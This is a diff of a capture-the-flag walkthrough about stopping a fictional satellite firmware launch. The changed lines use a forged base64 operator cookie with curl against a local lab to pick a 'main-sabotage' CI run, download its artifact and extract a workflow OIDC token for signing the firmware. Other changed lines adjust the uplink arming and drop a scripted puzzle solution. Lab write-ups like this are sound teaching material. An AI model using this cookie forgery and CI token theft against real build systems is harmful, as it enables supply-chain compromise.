@@ -293,20 +293,22 @@ Those run/artifact routes are gated by your **operator badge cookie** (the very 
 # the forged operator badge from Stage 1 (base64url of the operator JSON)
 BADGE='eyJjbGVhcmFuY2UiOiJvcGVyYXRvciIsImVtcGxveWVlIjoic2Vhc29uYWwtdHJvbGwtMDQyIiwicm91dGVzIjpbImxhbmRpbmciLCJtaXNzaW9uLWNvbnRyb2wiLCJmcm9zdGZvcmdlIl19'
 
-# 1) find your main-sabotage run and its id
+# (optional) list the runs to see what's there
 curl -s -H "Cookie: frostnet_access_badge=$BADGE" http://localhost:8088/frostforge/api/runs | jq .
 
-# 2) inspect that run to get the signed-firmware artifact id.  <RUN ID> shopuld be replaced with the actual run ID for the run in 'main-sabotage' branch that carries your latest commit comment
-curl -s -H "Cookie: frostnet_access_badge=$BADGE" http://localhost:8088/frostforge/api/runs/<RUN_ID> | jq .
-
-# 3) download the artifact and extract the workflow OIDC token
-curl -s -H "Cookie: frostnet_access_badge=$BADGE" \
-     http://localhost:8088/frostforge/api/artifacts/<ARTIFACT_ID>/download -o /tmp/sf.zip
+# auto-pick the newest main-sabotage run + its signed-firmware artifact, download it, extract the OIDC token
+RID=$(curl -s -H "Cookie: frostnet_access_badge=$BADGE" http://localhost:8088/frostforge/api/runs | jq -r '[.runs[]|select(.branch=="main-sabotage")]|max_by(.id)|.id')
+AID=$(curl -s -H "Cookie: frostnet_access_badge=$BADGE" http://localhost:8088/frostforge/api/runs/$RID | jq -r '.artifacts[]|select(.name=="signed-firmware")|.id')
+echo "run $RID / artifact $AID"
+curl -s -H "Cookie: frostnet_access_badge=$BADGE" http://localhost:8088/frostforge/api/artifacts/$AID/download -o /tmp/sf.zip
 python3 -c "import zipfile; z=zipfile.ZipFile('/tmp/sf.zip'); print(z.namelist()); open('/tmp/oidc.jwt','wb').write(z.read('oidc-token.jwt'))"
 cat /tmp/oidc.jwt; echo
 ```
 
-Step 1 confirms your run (`"branch": "main-sabotage"`, `"conclusion": "success"`); step 2's run detail lists the `signed-firmware` artifact, which contains exactly `frostlink.bin`, `frostlink.bin.sig`, `frostlink.bin.cert`, and `oidc-token.jwt`.
+The run list confirms your build (`"branch": "main-sabotage"`, `"conclusion": "success"`), and `namelist()` should print all four files — `['frostlink.bin', 'frostlink.bin.sig', 'frostlink.bin.cert', 'oidc-token.jwt']` — followed by the JWT.
+ 
+> ⚠️ **If `namelist()` shows only three files** (no `oidc-token.jwt`), the run built without the token in the bundle — the workflow's upload `path:` is missing the `build/oidc-token.jwt` line. It's an easy one to miss: Stage 4d adds the token *write* **and** the upload *path* entry, and applying only the first leaves the token on the runner but out of the artifact. Add the path line, push, and re-run the block above (it auto-selects the new run).
+
 
 > ⏱️ **Watch the clock.** The workflow OIDC token is valid for only **600 seconds (10 minutes)** from the run. If it has gone stale the bind returns `401 {"detail":"Release handoff identity has expired"}` — just mint a fresh one with an empty commit and grab the newest run's token before binding:
 > ```bash
@@ -326,7 +328,7 @@ The console then shows an **IMPORTED CANDIDATE** panel (RUN / COMMIT / FILES) an
 
 ### Stage 6 — Verify, trip FrostGuard, and restore the hijacked guard ###
 
-Everything from here runs in the **SAT-TECH terminal**. First, verify the bound candidate. `relay-verify` re-checks the cosign signature, the Fulcio identity and the Rekor transparency log, then queues the firmware for isolated hardware-in-the-loop (HIL) execution:
+Back in the **SAT-TECH terminal**, verify the bound candidate. `relay-verify` re-checks the cosign signature, the Fulcio identity and the Rekor transparency log, then queues the firmware for isolated hardware-in-the-loop (HIL) execution:
 
 ```bash
 sat-tech@release-relay:/home/sat-tech$ relay-verify
@@ -373,9 +375,10 @@ FrostGuard program-array slot 1 now points to the pinned fg_fs_audit program.
 The watchdog will validate the repair before clearing the uplink interlock.
 ```
 
-Then arm the uplink (`sat-uplink-cli arm` is just a wrapper for the same `POST /v1/arm`):
+Then arm the uplink — but **not on the same line as the restore**. The restore message said the watchdog validates the repair *before* clearing the interlock, so an immediate arm returns `409 Conflict`. Give it a few seconds first (`sat-uplink-cli arm` is just a wrapper for the same `POST /v1/arm`):
 
 ```bash
+sat-tech@release-relay:/home/sat-tech$ sleep 8
 sat-tech@release-relay:/home/sat-tech$ relay-api POST /v1/arm '{}'
 Ground Station Alpha has accepted the maintenance artifact.
 Manual constellation routing is required at Mission Control.
@@ -390,72 +393,15 @@ Uplink controls armed.
  
 The Mission Control console presents a 6×6 "Net"/pipes puzzle: each tile carries part of a circuit trace, and you rotate tiles until **every pad is powered** from the central source controller at (3,3). The ninth hint is genuinely good advice for solving it by hand — *"start at the board's edges, where a trace cannot cross the insulation, match neighbouring connections, and work toward the central controller"* — i.e. the border tiles have forced rotations, which constrain their neighbours, and so on inward.
  
-I solved it programmatically as a **constraint-satisfaction problem**: fix the border (a trace can't point off the board), enforce that adjacent tiles either both connect across their shared edge or both don't, and require full connectivity from the source. A short backtracking search found the 15 rotations needed. The board state and moves go through:
- 
-```js
-const board = await fetch('/api/finale', {credentials:'include'}).then(r=>r.json());
-// apply each rotation:
-await fetch('/api/finale/rotate', {
-  method:'POST', credentials:'include', headers:{'Content-Type':'application/json'},
-  body: JSON.stringify({ row, column, action_id: crypto.randomUUID() })   // <-- see below!
-});
-```
- 
-**The one that nearly broke me:** `action_id`. My solver was correct, but when I fired the moves the board barely changed, and I spent a while hunting a non-existent bug in my solver. The real cause: `action_id` is an **idempotency key**, and I was reusing the same value for every move. The server dedupes on it — so every rotate after the first was silently accepted as a 200 OK and did *nothing*. Switching to a fresh `crypto.randomUUID()` per move fixed it instantly: **36/36 pads powered, 0 faults, `route_locked: true`.**
- 
-> **The weakness (such as it is):** an idempotency key should recognise a replay and report "already processed," not return a cheerful success for work it didn't do. A silent no-op is indistinguishable from success, which is a nasty thing to debug.
- 
----
- 
-### Stage 8 — Arm the controls and hold the emergency stop ###
- 
-The home straight. The fifth hint is the operating manual: *"When the circuit locks, arm the guarded controls in their displayed order. Then hold the emergency stop until its authorization completes."*
- 
-First, arm the two guarded controls, **in the order they're shown**:
- 
-```js
-await fetch('/api/finale/safety-controls', {method:'POST', credentials:'include',
-  headers:{'Content-Type':'application/json'}, body: JSON.stringify({control:"firmware_cohort", active:true})});
-await fetch('/api/finale/safety-controls', {method:'POST', credentials:'include',
-  headers:{'Content-Type':'application/json'}, body: JSON.stringify({control:"constellation_failsafe", active:true})});
-```
- 
-Then the emergency stop, which is a genuine **press-and-hold**. You `prepare` it, and it returns an authorization handle plus a required hold time:
- 
-```js
-const p = await fetch('/api/finale/emergency-stop/prepare', {method:'POST', credentials:'include',
-  headers:{'Content-Type':'application/json'}, body: JSON.stringify({activation_mode:"hold"})}).then(r=>r.json());
-// p = { authorization_id, nonce, activation_mode:"hold", hold_milliseconds:1500, expires_at }
-```
- 
-You have to actually wait out the `hold_milliseconds` (1.5 s) before confirming — confirm too early and it rejects the hold; too late and the authorization expires. So: prepare, wait ~1.6 s, then confirm with the handle and a fresh idempotency key:
- 
-```js
-await new Promise(r => setTimeout(r, p.hold_milliseconds + 250));
-await fetch('/api/finale/emergency-stop', {method:'POST', credentials:'include',
-  headers:{'Content-Type':'application/json'},
-  body: JSON.stringify({ authorization_id: p.authorization_id, nonce: p.nonce, idempotency_key: crypto.randomUUID() })
-}).then(r=>r.json());
-// -> { success: true, finale: { authorization_state: "completed", ... } }
-```
- 
-And that's the win. The final mission state reads:
- 
-```
-mission_phase:        constellation_neutralized
-authorization_state:  completed
-transmission_status:  accepted  ("recognized success acknowledgement")
-```
- 
-with the server's own event log telling the whole story end to end:
- 
-```
-release_candidate_imported -> firmware_verified -> xdp_filter_crashed ->
-tail_call_chain_cleaned -> finale_armed -> finale_route_locked ->
-constellation_emergency_stop -> mission_result_transmitted
-```
+Here is what the solved board looks like:
+
+<img width="1010" height="808" alt="image" src="https://github.com/user-attachments/assets/3a91259c-a3af-4d14-97c0-025dbdd79e64" />
+
+Once the board is powered, you can arm the 'Firmware Cohort' and the 'Constellation Failsafe', then press and hold the big red '**EMERGENCY STOP**' button.
 
 
+And that's the win. **FROSTLINK LAUNCH ABORTED**
+ 
  
 **The launch is stopped. Angel Candysalt gets her Christmas Eve, and so does everyone under that constellation.** 🎄
 
